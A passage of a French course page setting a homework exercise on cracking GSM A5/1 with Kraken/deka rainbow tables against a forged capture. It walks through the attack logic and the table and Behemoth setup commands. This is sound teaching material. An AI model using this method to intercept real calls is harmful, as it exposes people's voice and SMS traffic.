@@ -1,0 +1,1076 @@
+<!DOCTYPE html>
+<html xmlns="http://www.w3.org/1999/xhtml" lang="fr" xml:lang="fr">
+<head>
+  <meta charset="utf-8" />
+  <meta name="generator" content="pandoc" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes" />
+  <meta name="keywords" content="crazy danish hacker, Frank A.
+Stevenson, Karsten Nohl, Sylvain Munaut, tsaitgaist, Harald Welte,
+LaF0rge, Dieter Spaar, Holger Freyther, Domonkos Tomcsányi, Ferran
+Casanovas, joswr1ght, JPaulMora, bbaranoff, Osmocom, OsmocomBB, SRLabs,
+Security Research Labs, A5/1, A5/1 cracking, A5/3, Kraken, deka,
+behemoth, typhon-vx, TableConvert, rainbow tables, TMTO, time-memory
+trade-off, Berlin tables, COMP128, COMP128v1, Ki, Kc, keystream, LFSR,
+GSM, GSM security, GSM sniffing, 2G, baseband, Calypso, gr-gsm, grgsm,
+gnuradio, SDR, software defined radio, WEP, aircrack-ng, forge IQ, IMSI,
+TMSI, IMSI catcher, SACCH, SI5, BCCH, SDCCH, airprobe, gammu, SIMtrace,
+OsmoBTS, OsmoBSC, OsmoMSC, OsmoHLR, 27C3, 26C3, CCC, Chaos Computer
+Club, c54x, baseband emulation, osmo-operator, pentest, telco" />
+  <meta name="description" content="DM (pas TP) : casser A5/1 de la capture au Kc avec Kraken/deka, puis déchiffrer l'appel. Copies uniques forgées en I/Q par le banc, 8 questions chaînées, correction en une ligne. Une évaluation de l'ère post-LLM — pour Karsten Nohl." />
+  <title>Casser A5/1 — de la capture au Kc (DM)</title>
+  <style>
+    html {
+      color: #1a1a1a;
+      background-color: #fdfdfd;
+    }
+    body {
+      margin: 0 auto;
+      max-width: 36em;
+      padding-left: 50px;
+      padding-right: 50px;
+      padding-top: 50px;
+      padding-bottom: 50px;
+      hyphens: auto;
+      overflow-wrap: break-word;
+      text-rendering: optimizeLegibility;
+      font-kerning: normal;
+    }
+    @media (max-width: 600px) {
+      body {
+        font-size: 0.9em;
+        padding: 12px;
+      }
+      h1 {
+        font-size: 1.8em;
+      }
+    }
+    @media print {
+      html {
+        background-color: white;
+      }
+      body {
+        background-color: transparent;
+        color: black;
+        font-size: 12pt;
+      }
+      p, h2, h3 {
+        orphans: 3;
+        widows: 3;
+      }
+      h2, h3, h4 {
+        page-break-after: avoid;
+      }
+    }
+    p {
+      margin: 1em 0;
+    }
+    a {
+      color: #1a1a1a;
+    }
+    a:visited {
+      color: #1a1a1a;
+    }
+    img {
+      max-width: 100%;
+    }
+    svg {
+      height: auto;
+      max-width: 100%;
+    }
+    h1, h2, h3, h4, h5, h6 {
+      margin-top: 1.4em;
+    }
+    h5, h6 {
+      font-size: 1em;
+      font-style: italic;
+    }
+    h6 {
+      font-weight: normal;
+    }
+    ol, ul {
+      padding-left: 1.7em;
+      margin-top: 1em;
+    }
+    li > ol, li > ul {
+      margin-top: 0;
+    }
+    blockquote {
+      margin: 1em 0 1em 1.7em;
+      padding-left: 1em;
+      border-left: 2px solid #e6e6e6;
+      color: #606060;
+    }
+    code {
+      font-family: Menlo, Monaco, Consolas, 'Lucida Console', monospace;
+      font-size: 85%;
+      margin: 0;
+      hyphens: manual;
+    }
+    pre {
+      margin: 1em 0;
+      overflow: auto;
+    }
+    pre code {
+      padding: 0;
+      overflow: visible;
+      overflow-wrap: normal;
+    }
+    .sourceCode {
+     background-color: transparent;
+     overflow: visible;
+    }
+    hr {
+      background-color: #1a1a1a;
+      border: none;
+      height: 1px;
+      margin: 1em 0;
+    }
+    table {
+      margin: 1em 0;
+      border-collapse: collapse;
+      width: 100%;
+      overflow-x: auto;
+      display: block;
+      font-variant-numeric: lining-nums tabular-nums;
+    }
+    table caption {
+      margin-bottom: 0.75em;
+    }
+    tbody {
+      margin-top: 0.5em;
+      border-top: 1px solid #1a1a1a;
+      border-bottom: 1px solid #1a1a1a;
+    }
+    th {
+      border-top: 1px solid #1a1a1a;
+      padding: 0.25em 0.5em 0.25em 0.5em;
+    }
+    td {
+      padding: 0.125em 0.5em 0.25em 0.5em;
+    }
+    header {
+      margin-bottom: 4em;
+      text-align: center;
+    }
+    #TOC li {
+      list-style: none;
+    }
+    #TOC ul {
+      padding-left: 1.3em;
+    }
+    #TOC > ul {
+      padding-left: 0;
+    }
+    #TOC a:not(:hover) {
+      text-decoration: none;
+    }
+    code{white-space: pre-wrap;}
+    span.smallcaps{font-variant: small-caps;}
+    div.columns{display: flex; gap: min(4vw, 1.5em);}
+    div.column{flex: auto; overflow-x: auto;}
+    div.hanging-indent{margin-left: 1.5em; text-indent: -1.5em;}
+    /* The extra [class] is a hack that increases specificity enough to
+       override a similar rule in reveal.js */
+    ul.task-list[class]{list-style: none;}
+    ul.task-list li input[type="checkbox"] {
+      font-size: inherit;
+      width: 0.8em;
+      margin: 0 0.8em 0.2em -1.6em;
+      vertical-align: middle;
+    }
+    .display.math{display: block; text-align: center; margin: 0.5rem auto;}
+    /* CSS for syntax highlighting */
+    pre > code.sourceCode { white-space: pre; position: relative; }
+    pre > code.sourceCode > span { line-height: 1.25; }
+    pre > code.sourceCode > span:empty { height: 1.2em; }
+    .sourceCode { overflow: visible; }
+    code.sourceCode > span { color: inherit; text-decoration: inherit; }
+    div.sourceCode { margin: 1em 0; }
+    pre.sourceCode { margin: 0; }
+    @media screen {
+    div.sourceCode { overflow: auto; }
+    }
+    @media print {
+    pre > code.sourceCode { white-space: pre-wrap; }
+    pre > code.sourceCode > span { display: inline-block; text-indent: -5em; padding-left: 5em; }
+    }
+    pre.numberSource code
+      { counter-reset: source-line 0; }
+    pre.numberSource code > span
+      { position: relative; left: -4em; counter-increment: source-line; }
+    pre.numberSource code > span > a:first-child::before
+      { content: counter(source-line);
+        position: relative; left: -1em; text-align: right; vertical-align: baseline;
+        border: none; display: inline-block;
+        -webkit-touch-callout: none; -webkit-user-select: none;
+        -khtml-user-select: none; -moz-user-select: none;
+        -ms-user-select: none; user-select: none;
+        padding: 0 4px; width: 4em;
+        color: #aaaaaa;
+      }
+    pre.numberSource { margin-left: 3em; border-left: 1px solid #aaaaaa;  padding-left: 4px; }
+    div.sourceCode
+      {   }
+    @media screen {
+    pre > code.sourceCode > span > a:first-child::before { text-decoration: underline; }
+    }
+    code span.al { color: #ff0000; font-weight: bold; } /* Alert */
+    code span.an { color: #60a0b0; font-weight: bold; font-style: italic; } /* Annotation */
+    code span.at { color: #7d9029; } /* Attribute */
+    code span.bn { color: #40a070; } /* BaseN */
+    code span.bu { color: #008000; } /* BuiltIn */
+    code span.cf { color: #007020; font-weight: bold; } /* ControlFlow */
+    code span.ch { color: #4070a0; } /* Char */
+    code span.cn { color: #880000; } /* Constant */
+    code span.co { color: #60a0b0; font-style: italic; } /* Comment */
+    code span.cv { color: #60a0b0; font-weight: bold; font-style: italic; } /* CommentVar */
+    code span.do { color: #ba2121; font-style: italic; } /* Documentation */
+    code span.dt { color: #902000; } /* DataType */
+    code span.dv { color: #40a070; } /* DecVal */
+    code span.er { color: #ff0000; font-weight: bold; } /* Error */
+    code span.ex { } /* Extension */
+    code span.fl { color: #40a070; } /* Float */
+    code span.fu { color: #06287e; } /* Function */
+    code span.im { color: #008000; font-weight: bold; } /* Import */
+    code span.in { color: #60a0b0; font-weight: bold; font-style: italic; } /* Information */
+    code span.kw { color: #007020; font-weight: bold; } /* Keyword */
+    code span.op { color: #666666; } /* Operator */
+    code span.ot { color: #007020; } /* Other */
+    code span.pp { color: #bc7a00; } /* Preprocessor */
+    code span.sc { color: #4070a0; } /* SpecialChar */
+    code span.ss { color: #bb6688; } /* SpecialString */
+    code span.st { color: #4070a0; } /* String */
+    code span.va { color: #19177c; } /* Variable */
+    code span.vs { color: #4070a0; } /* VerbatimString */
+    code span.wa { color: #60a0b0; font-weight: bold; font-style: italic; } /* Warning */
+  </style>
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Rye&family=Barlow:wght@400;600&family=IBM+Plex+Mono&display=swap">
+  <style>
+  html{background:#131018}
+  :root{--ink:#131018;--bone:#efe6d2;--dim:#a99f8d;--sun:#e0653a;--moon:#a9b7de;--line:rgba(239,230,210,.14)}
+  body{margin:0 auto;max-width:860px;padding:32px 20px 80px;background:var(--ink);color:var(--bone);
+   font:17px/1.6 "Barlow",-apple-system,"Segoe UI",sans-serif}
+  h1{font-family:Rye,serif;color:var(--sun);font-weight:400;line-height:1.2}
+  h2{font-family:Rye,serif;font-weight:400;border-bottom:1px solid var(--line);padding-bottom:4px;margin-top:2.2em}
+  h3{color:var(--moon)}
+  a{color:var(--moon)}
+  code,pre{font-family:"IBM Plex Mono",monospace;font-size:.88em}
+  code{background:#1f1a26;padding:1px 5px;border-radius:3px}
+  pre{background:#1c1822;border:1px solid var(--line);padding:12px 14px;overflow-x:auto;border-radius:4px}
+  pre code{background:none;padding:0}
+  table{border-collapse:collapse;width:100%;margin:1em 0;font-size:.95em}
+  th,td{border:1px solid var(--line);padding:6px 10px;text-align:left;vertical-align:top}
+  th{background:#1f1a26}
+  blockquote{margin:1.2em 0;padding:8px 16px;border-left:3px solid var(--sun);background:#1c1822;color:var(--bone)}
+  blockquote p{margin:.4em 0}
+  hr{border:0;border-top:1px solid var(--line);margin:2em 0}
+  body{max-width:860px;padding:32px 20px 80px}</style>
+<link rel="stylesheet" href="/fonts/fonts.css">
+<link rel="stylesheet" href="/c3-page.css?v=2b87b30d91">
+</head>
+<body>
+<h1 id="casser-a51--de-la-capture-au-kc-à-la-main">Casser A5/1 — de la
+capture au Kc, à la main</h1>
+<!--c3-refs--><style>
+a.c3-ref{display:inline-block;margin:0 .2em;padding:.02em .5em;background:#F28931;color:#031202!important;font-weight:700;
+ font-size:.85em;line-height:1.5;text-decoration:none!important;border:0!important;white-space:nowrap;font-family:"Hack",monospace}
+a.c3-ref:hover{background:#FAB93E;color:#031202!important}
+.c3-refs{display:flex;flex-wrap:wrap;align-items:center;gap:8px 10px;margin:1.2em 0 1.6em;padding:.7em .9em;border:2px solid #F28931;
+ font-family:"Hack",monospace;font-size:.85rem;line-height:1.4;text-align:left}
+.c3-refs .t{font-family:"Jersey 10","Hack",monospace;font-size:1.5rem;line-height:1;color:#F28931;letter-spacing:1px;margin-right:.3em}
+.c3-refs a{display:inline-block;padding:.2em .6em;background:#F28931;color:#031202!important;text-decoration:none!important;border:0!important;font-weight:700}
+.c3-refs a small{font-weight:400;font-size:.92em}
+.c3-refs a:hover{background:#FAB93E;color:#031202!important}
+.c3-refs.side{flex-direction:column;align-items:stretch;margin:1.2em .9em;gap:6px}
+@media print{.c3-refs,a.c3-ref{display:none!important}}
+</style><nav class="c3-refs" aria-label="Voir aussi"><span class="t">voir aussi</span><a href="/tp/">TP <small>— le banc GSM sans radio</small></a><a href="/fight/">FIGHT <small>— l'arène A5/1</small></a><a href="/cours/fr/2G/a51.html">cours A5/1 <small>— le chapitre du cours</small></a><a href="/c54x_exe/">c54x_exe <small>— l'émulateur du DSP</small></a><a href="/talk/">le talk <small>— les slides du 40C3</small></a><a href="/about/">about <small>— le dossier CCC</small></a></nav><!--/c3-refs-->
+
+
+
+
+
+<p><em>Pour Karsten Nohl, qui l'a cassé en public au 27C3 (2010). Et
+parce qu'un LLM, lui, va souffrir.</em></p>
+<blockquote>
+<p><strong>C'est un DM, pas un TP.</strong> On ne casse pas A5/1 en
+séance : il faut ~4 To sur disque (2 To de tables <code>.dlt</code> + 2
+To d'index créé par behemoth), un GPU et deka installé. Ce devoir
+<strong>se fait à la maison</strong>, sur sa propre infrastructure, en
+prenant le temps. Le TP, lui (interface, IMSI, authentification,
+chiffrement), reste en salle : <a
+href="https://c54x.org/tp">c54x.org/tp</a>.</p>
+</blockquote>
+<p>Récupérer le <strong>Kc de session</strong> d'une communication GSM
+chiffrée, puis <strong>déchiffrer l'appel entier</strong>, à partir
+d'une capture — par attaque à <strong>plaintext connu</strong> +
+<strong>tables arc-en-ciel A5/1</strong> (Kraken / deka). Le banc n'émet
+aucune onde : l'I/Q est <strong>forgé</strong> (démo « Nohl, sans les
+ondes »).</p>
+<blockquote>
+<p><strong>La règle du jeu.</strong> On vous donne une <strong>capture
+chiffrée</strong> dont vous <strong>ne connaissez pas le Ki</strong>.
+C'est tout l'intérêt : un attaquant n'a jamais le Ki. Si vous l'aviez,
+<code>Kc = COMP128v1(Ki, RAND)</code> se calcule en une ligne et il n'y
+a <strong>rien à casser</strong> — c'est pourquoi le défi vous le cache.
+Votre livrable : le <strong>Kc</strong>, plus la trace du crack (bursts
+chiffrés, keystream, état <code>@ bitpos</code>, framecount) qui prouve
+que les <strong>tables</strong> ont servi. Seul l'enseignant, qui
+détient le Ki, valide.</p>
+</blockquote>
+<blockquote>
+<p><strong>Cadre légal.</strong> A5/1 est le chiffrement de l'interface
+air 2G, cassé publiquement depuis 2009 (Nohl / Munaut, 27C3). Ce module
+est pédagogique et réservé à la recherche, au pentest autorisé ou à la
+démonstration légale, <strong>sur un réseau dont vous avez le
+contrôle</strong> (ici, votre banc). Intercepter les communications
+d'autrui sans autorisation est illégal.</p>
+</blockquote>
+<blockquote>
+<p><strong>En une phrase.</strong> On XORe un burst chiffré avec le même
+burst <strong>en clair</strong> (un System Information, prévisible) pour
+obtenir du <strong>keystream</strong> ; les tables arc-en-ciel
+(deka/Kraken) remontent ce keystream à l'<strong>état interne</strong>
+A5/1 ; <code>find_kc</code> en tire le <strong>Kc</strong> — vérifié sur
+une 2ᵉ trame — et avec le Kc on rejoue A5/1 sur <strong>toutes</strong>
+les trames : la voix, les SMS, tout tombe en clair.</p>
+</blockquote>
+<h2 id="le-principe--un-dm-infaisable-par-un-llm">Le principe : un DM
+infaisable par un LLM</h2>
+<p>Ce <strong>DM</strong> — aboutissement du TP
+(<code>c54x.org/tp</code>) — repose sur une idée empruntée à la
+complexité : <strong>vérifier une réponse est facile ; la produire est
+difficile.</strong> Un programme recoupe en une ligne qu'un Kc est juste
+; mais pour l'<em>obtenir</em>, il faut avoir capturé une session
+chiffrée, extrait le plaintext, cassé A5/1 par les tables, confirmé avec
+<code>find_kc</code>. La réponse n'est pas une connaissance qu'on récite
+: c'est une <strong>mesure</strong>, arrachée au banc, qui ne se trouve
+nulle part en ligne. C'est, au fond, <strong>le même principe qu'un TP
+WEP à l'<code>aircrack-ng</code></strong> — on capture du trafic,
+l'outil retrouve la clé, le corrigé la recoupe — mais <strong>en bien
+plus obscur</strong> : là où aircrack casse WEP sur un portable en
+quelques minutes, A5/1 exige ~4 To de tables, un GPU et toute la
+plomberie Kraken/deka/Behemoth. Même geste pédagogique, barrière d'un
+autre ordre.</p>
+<p><strong>Pourquoi un LLM ne peut pas le faire.</strong> Mettez un
+agent, même avec tout le web, devant ce DM : il bute sur ce qu'aucun
+raisonnement ne remplace.</p>
+<ul>
+<li><strong>Le Ki est caché.</strong> Sans lui,
+<code>Kc = COMP128v1(Ki, RAND)</code> est hors de portée ; le seul
+chemin restant passe par les tables. Avec le Ki il n'y aurait rien à
+casser — c'est pour ça qu'on le retire.</li>
+<li><strong>L'infrastructure ne s'invente pas.</strong> ~4 To sur disque
+(<strong>2 To de <code>.dlt</code> + 2 To d'index behemoth</strong>, sur
+le disque), un GPU, <strong>deka</strong> vivant sur <code>:6666</code>.
+Rien de tout ça ne tient dans une réponse.</li>
+<li><strong>C'est probabiliste et bit-exact.</strong> ~22 % de touche
+par table, un seul burst bruité tue le bloc ; et le SI5 doit être
+ré-encodé <strong>au bit près</strong> (GSM 05.03). On ne bluffe pas ces
+valeurs.</li>
+<li><strong>La preuve est liée à <em>sa</em> capture.</strong> Chaque
+copie est un <code>.cfile</code> unique, <strong>forgé en I/Q</strong>
+sous un Kc propre à l'étudiant. Fabriquer une trace cohérente (bursts,
+keystream, état <code>@ bitpos</code>, Kc) reviendrait à refaire
+l'attaque sur cette capture précise. Il n'y a pas de raccourci à
+halluciner.</li>
+</ul>
+<p>Un LLM aide à <em>monter la plomberie</em> — adapter Behemoth,
+scripter, lire la norme — mais il ne <strong>produit pas la
+mesure</strong>. Il vous amène au banc ; il ne casse pas à votre
+place.</p>
+<p><strong>Et s'il est rendu juste, c'est que l'étudiant a reproduit
+Nohl.</strong> C'est le cœur du dispositif : comme il n'existe aucun
+raccourci, une chaîne D1–D8 correcte <strong>ne peut</strong> venir que
+du travail réel — capturer, isoler le SDCCH/8, reconnaître le SI5,
+XORer, soumettre à Kraken/deka, remonter l'état, <code>find_kc</code>,
+déchiffrer l'appel. Autrement dit, rendre ce DM, c'est <strong>avoir
+refait, de bout en bout, l'attaque de Karsten Nohl au 27C3
+(2010)</strong>. En 2010, Nohl n'a pas prouvé qu'A5/1 était
+<em>calculatoirement</em> cassable — il l'était sur le papier — mais que
+la sécurité ne tenait qu'à <strong>qui avait payé la mémoire
+d'avance</strong>. Ici la copie juste <strong>est</strong> cette preuve,
+refaite par l'étudiant. La réussite n'est donc pas une fraude à
+débusquer : c'est <strong>l'objectif pédagogique lui-même</strong>.
+L'évaluation et la maîtrise sont le même acte.</p>
+<p><strong>Pourquoi le chaînage tient (et pourquoi le prof lève à peine
+les yeux).</strong> Les réponses ne sont pas indépendantes : elles sont
+<strong>liées</strong> par des relations que le correcteur recalcule —
+sur /dm, le keystream = bursts ⊕ SI5, l'état rejoué redonne le
+keystream, le Kc redonne la session, et il doit égaler le Kc que
+l'enseignant tire du Ki secret. Inventer un nombre force à inventer,
+cohérents, tous ceux qui en dépendent : une vraie capture satisfait ces
+contraintes sans effort, une copie fabriquée en viole presque toujours
+une. Le chaînage transforme la liste de questions en <strong>système de
+contraintes</strong>. Côté correcteur, c'est symétrique : la grille se
+vérifie <strong>toute seule</strong> (comparer le Kc rendu à
+<code>table_kc.txt</code>), et <strong>le prof n'a qu'à peine à lever le
+nez</strong> — son jugement se concentre sur les rares copies
+incohérentes.</p>
+<p><strong>Ce que ça dessine pour l'ère post-LLM.</strong> Le modèle
+n'est plus l'ennemi à interdire, c'est un <strong>outil que l'étudiant
+utilise</strong> pour avancer. Le jugement porte sur ce qu'un modèle ne
+peut pas fabriquer : une <strong>preuve expérimentale
+cohérente</strong>, ancrée à un système qu'on contrôle. Matrice
+réutilisable au-delà du GSM — des questions fermées, vérifiables,
+<strong>insolubles sans avoir touché le banc</strong>. <em>Let LLM
+suffer</em> : non par défi gratuit, mais parce que c'est exactement là
+que recommence l'apprentissage.</p>
+<hr />
+<h2 id="1-la-logique-décomposée">1. La logique, décomposée</h2>
+<p>Sept maillons. Chacun a une entrée, une sortie, et une raison d'être.
+On ne « casse » qu'au maillon 5.</p>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>Maillon</th>
+<th>Entrée → sortie</th>
+<th>Pourquoi ça marche</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td><strong>Kc</strong></td>
+<td>Ki + RAND → Kc (COMP128v1)</td>
+<td>Le réseau et la SIM dérivent la <strong>même</strong> clé de 64
+bits. <strong>L'attaquant n'a pas le Ki</strong> : c'est pour ça qu'il
+doit casser. (Avec le Ki, cette ligne suffit — rien à casser.)</td>
+</tr>
+<tr>
+<td>2</td>
+<td><strong>A5/1</strong></td>
+<td>(Kc, numéro de trame FN) → keystream</td>
+<td>Chiffrement par flot : <code>chiffré = clair ⊕ keystream</code>. Le
+keystream ne dépend <strong>que</strong> de (Kc, FN).</td>
+</tr>
+<tr>
+<td>3</td>
+<td><strong>Plaintext connu</strong></td>
+<td>BCCH (clair) → SI5/SI6 attendu</td>
+<td>La SACCH répète le même System Information toutes les <strong>102
+trames</strong> ; son contenu se lit en clair sur le BCCH, jamais
+chiffré.</td>
+</tr>
+<tr>
+<td>4</td>
+<td><strong>Keystream</strong></td>
+<td>chiffré ⊕ clair → 114 bits</td>
+<td>XOR d'un burst SACCH chiffré avec le SI5 ré-encodé : le texte
+s'annule, le keystream reste.</td>
+</tr>
+<tr>
+<td>5</td>
+<td><strong>État interne</strong></td>
+<td>keystream (≥ 64 b) → état A5/1 64 b</td>
+<td><strong>Le seul maillon « dur ».</strong> Compromis temps-mémoire :
+les tables arc-en-ciel (deka/Kraken, ~4 To sur disque) inversent
+A5/1.</td>
+</tr>
+<tr>
+<td>6</td>
+<td><strong>Kc</strong></td>
+<td>état + FN + 2ᵉ trame → Kc</td>
+<td><code>find_kc</code> rembobine l'état jusqu'à FN=0 : c'est le Kc.
+Confirmé sur une 2ᵉ trame (pas de faux positif).</td>
+</tr>
+<tr>
+<td>7</td>
+<td><strong>Tout en clair</strong></td>
+<td>Kc → keystream(FN) ∀FN</td>
+<td>Avec le Kc, on régénère le keystream de chaque trame et on déchiffre
+la session complète (voix, SMS).</td>
+</tr>
+</tbody>
+</table>
+<p>L'astuce de Nohl : <strong>on n'inverse jamais A5/1 par le
+calcul.</strong> On a précalculé des milliards d'états et leurs
+keystreams dans des tables (une fois pour toutes, ~4 To), et on
+<strong>cherche</strong> l'état qui produit notre keystream. Produire
+est difficile ; chercher est rapide — c'est exactement un problème de
+classe NP retourné par la mémoire.</p>
+<h3 id="a51-en-deux-lignes">A5/1 en deux lignes</h3>
+<p>Trois registres à décalage à rétroaction linéaire (LFSR) de 19, 22 et
+23 bits (64 au total), cadencés par <strong>majorité</strong> (clocking
+irrégulier). Initialisation : 64 cycles avec Kc, puis 22 cycles avec le
+FN, puis 100 cycles à vide. Ensuite chaque trame produit 2×114 bits de
+keystream (voie montante + descendante). C'est ce clocking par majorité
+qui rend l'inversion directe coûteuse — et les tables, précieuses.</p>
+<hr />
+<h2 id="2-préparer-les-tables-le-plus-long-une-fois-pour-toutes">2.
+Préparer les tables (le plus long, une fois pour toutes)</h2>
+<p>Rien de tout ça ne marche sans <strong>les tables arc-en-ciel
+A5/1</strong> et un cracker qui sait les lire. C'est la vraie barrière :
+des téraoctets, des heures d'indexation, un GPU. Un LLM ne franchit pas
+ça.</p>
+<h3 id="21-récupérer-les-tables-40-dlt-17-to">2.1 Récupérer les tables
+(40 <code>.dlt</code>, ~1,7 To)</h3>
+<p>Le <strong>set complet</strong> « Berlin A5/1 » (Nohl/Kraken) =
+<strong>40 fichiers <code>.dlt</code></strong> delta-codés, <strong>~1,7
+To</strong> au total, qui couvrent l'espace des états. On les tire en
+<strong>DL direct</strong> (ou torrent, projet TMTO SRLabs) ; empreintes
+MD5 sur <code>jenda.hrach.eu/f2/tables.txt</code>. À stocker sur un
+<strong>disque dédié</strong>.</p>
+<pre><code># tables SRLabs A5/1 — 40 .dlt, ~1,7 To
+$ mkdir -p /mnt/tables/gsm &amp;&amp; cd /mnt/tables/gsm
+$ # ... (DL direct / torrent) ...   puis vérifier les MD5 (tables.txt)</code></pre>
+<h3
+id="22-construire-kraken-et-préparer-le-second-disque-behemoth-py27">2.2
+Construire Kraken et préparer le second disque (<code>behemoth</code>,
+py27)</h3>
+<p><strong>a) Volumes LVM pour les index</strong> (2 × ~40 Go par table,
+~100 Go par volume) :</p>
+<div class="sourceCode" id="cb2"><pre
+class="sourceCode bash"><code class="sourceCode bash"><span id="cb2-1"><a href="#cb2-1" aria-hidden="true" tabindex="-1"></a><span class="fu">sudo</span> vgcreate indexes /dev/nvme1n1p1</span>
+<span id="cb2-2"><a href="#cb2-2" aria-hidden="true" tabindex="-1"></a><span class="fu">sudo</span> lvcreate <span class="at">-n</span> lvol0 <span class="at">-L</span> 100G indexes <span class="kw">;</span> <span class="fu">sudo</span> lvcreate <span class="at">-n</span> lvol1 <span class="at">-L</span> 100G indexes <span class="kw">;</span> <span class="fu">sudo</span> lvcreate <span class="at">-n</span> lvol2 <span class="at">-L</span> 100G indexes</span></code></pre></div>
+<p><strong>b) Python 2.7 pour Behemoth</strong> (conda) :</p>
+<div class="sourceCode" id="cb3"><pre
+class="sourceCode bash"><code class="sourceCode bash"><span id="cb3-1"><a href="#cb3-1" aria-hidden="true" tabindex="-1"></a><span class="fu">wget</span> https://repo.anaconda.com/miniconda/Miniconda3-latest-Linux-x86_64.sh <span class="at">-O</span> ~/miniconda3/miniconda.sh</span>
+<span id="cb3-2"><a href="#cb3-2" aria-hidden="true" tabindex="-1"></a><span class="fu">bash</span> ~/miniconda3/miniconda.sh <span class="at">-b</span> <span class="at">-u</span> <span class="at">-p</span> ~/miniconda3 <span class="kw">&amp;&amp;</span> <span class="fu">rm</span> ~/miniconda3/miniconda.sh</span>
+<span id="cb3-3"><a href="#cb3-3" aria-hidden="true" tabindex="-1"></a><span class="bu">source</span> ~/miniconda3/bin/activate <span class="kw">&amp;&amp;</span> <span class="ex">conda</span> create <span class="at">-n</span> py27 python=2.7 <span class="kw">&amp;&amp;</span> <span class="ex">conda</span> activate py27</span></code></pre></div>
+<p><strong>c) Cloner Kraken (dépôt de joswr1ght) et patcher</strong> —
+<code>stropts.h</code> n'existe plus sur les systèmes récents, on le
+remplace par <code>sys/ioctl.h</code> dans <code>DeltaLookup.cpp</code>
+et <code>SSDlookup.cpp</code> :</p>
+<div class="sourceCode" id="cb4"><pre
+class="sourceCode bash"><code class="sourceCode bash"><span id="cb4-1"><a href="#cb4-1" aria-hidden="true" tabindex="-1"></a><span class="fu">git</span> clone https://github.com/joswr1ght/kraken <span class="kw">&amp;&amp;</span> <span class="bu">cd</span> kraken/indexes</span>
+<span id="cb4-2"><a href="#cb4-2" aria-hidden="true" tabindex="-1"></a><span class="fu">cp</span> tables.conf.sample tables.conf                  <span class="co"># puis éditer selon tes LVM</span></span>
+<span id="cb4-3"><a href="#cb4-3" aria-hidden="true" tabindex="-1"></a><span class="fu">patch</span> <span class="at">-p0</span> kraken.patch                             <span class="co"># (sed stropts.h -&gt; sys/ioctl.h)</span></span>
+<span id="cb4-4"><a href="#cb4-4" aria-hidden="true" tabindex="-1"></a><span class="bu">cd</span> ~/kraken <span class="kw">&amp;&amp;</span> <span class="fu">make</span> noati <span class="kw">&amp;&amp;</span> <span class="kw">(</span><span class="bu">cd</span> a5_cpu <span class="kw">&amp;&amp;</span> <span class="ex">./build.sh</span><span class="kw">)</span> <span class="kw">&amp;&amp;</span> <span class="kw">(</span><span class="bu">cd</span> Kraken <span class="kw">&amp;&amp;</span> <span class="ex">./build.sh</span><span class="kw">)</span></span>
+<span id="cb4-5"><a href="#cb4-5" aria-hidden="true" tabindex="-1"></a><span class="fu">make</span> <span class="at">-C</span> TableConvert <span class="kw">&amp;&amp;</span> <span class="fu">make</span> <span class="at">-C</span> Utilities</span></code></pre></div>
+<p><strong>d) <code>tables.conf</code> — un par disque, et le but est
+d'atteindre 40 tables.</strong> La répartition est libre : 4 disques ×
+10 tables, 2 disques × 20, etc. Chaque disque a son propre
+<code>tables.conf</code> (ses devices et ses lignes
+<code>Table:</code>), puis Behemoth tourne sur chacun. Celui ci-dessous
+est un exemple de 2 devices × 5 tables ; l'important est que la somme
+fasse 40.</p>
+<pre><code>#Devices:  dev/node max_tables
+Device: /dev/indexes/lvol2 5
+Device: /dev/indexes/lvol3 5
+
+#Tables: dev id(advance) offset
+Table: 0 220 10230895
+Table: 0 250 30688643
+Table: 0 196 0
+Table: 0 204 20458654
+Table: 0 260 40928904
+Table: 1 180 30697677
+Table: 1 188 40926561
+Table: 1 212 10229941
+Table: 1 230 20463312
+Table: 1 238 0</code></pre>
+<h3
+id="22bis-behemoth--créer-le-second-disque-lindex-à-partir-des-dlt">2.2bis
+<code>behemoth</code> — créer le second disque (l'index) à partir des
+<code>.dlt</code></h3>
+<p>Les <code>.dlt</code> <strong>ne se cherchent pas tels quels</strong>
+: <strong><code>behemoth</code></strong> (dans le <strong>dépôt Kraken
+de joswr1ght</strong>) lit les tables du <strong>disque 1</strong> et
+<strong>écrit l'index sur un <em>second disque</em></strong> — ce que
+Kraken et deka liront ensuite pour retrouver un état en secondes. C'est
+<strong>l'étape longue</strong> (des heures), et elle <strong>double
+l'espace</strong> : ~1,7–2 To de <code>.dlt</code> → **~2 To d'index**
+(≈ <strong>~4 To au total</strong>).</p>
+<blockquote>
+<p><strong>⚠ Attention — ça efface le disque.</strong> behemoth écrit
+<strong>en brut sur un périphérique bloc</strong>, pas dans un système
+de fichiers. En créant le <strong>disque 2</strong> à partir du
+<strong>disque 1</strong>, si tu <strong>te trompes de device</strong>
+(<code>sdb</code> au lieu de <code>sda</code>, ou l'inverse), tu
+<strong>écrases tout</strong> — ton système ou tes <code>.dlt</code>
+sources — <strong>sans corbeille, sans retour</strong>. Repère les
+disques par <strong>UUID</strong> (<code>/dev/disk/by-uuid/…</code>,
+<strong>jamais</strong> <code>/dev/sdX</code> qui peut changer au
+reboot) et <strong>vérifie trois fois</strong> la cible avant de
+lancer.</p>
+</blockquote>
+<pre><code>$ git clone https://github.com/joswr1ght/kraken &amp;&amp; cd kraken
+# behemoth lit les .dlt (disque 1) et écrit l&#39;index sur le disque 2 (device BRUT)
+$ python indexes/Behemoth.py        # device cible par UUID — TRIPLE-vérifier avant d&#39;écrire !</code></pre>
+<p><strong>e) Lancer Behemoth</strong> (il écrit chaque table sur son
+volume) :</p>
+<div class="sourceCode" id="cb7"><pre
+class="sourceCode bash"><code class="sourceCode bash"><span id="cb7-1"><a href="#cb7-1" aria-hidden="true" tabindex="-1"></a><span class="kw">(</span><span class="ex">py27</span><span class="kw">)</span> <span class="ex">$</span> python Behemoth.py /root/kraken/indexes</span>
+<span id="cb7-2"><a href="#cb7-2" aria-hidden="true" tabindex="-1"></a><span class="ex">Adding</span> table: a51_table_124.dlt 124</span>
+<span id="cb7-3"><a href="#cb7-3" aria-hidden="true" tabindex="-1"></a><span class="ex">Running</span> <span class="st">&quot;.../TableConvert di a51_table_124.dlt /dev/indexes/lvol0:0 124.idx&quot;</span></span>
+<span id="cb7-4"><a href="#cb7-4" aria-hidden="true" tabindex="-1"></a><span class="ex">6202165651</span> chains written, 54.09 bits pr chain.</span>
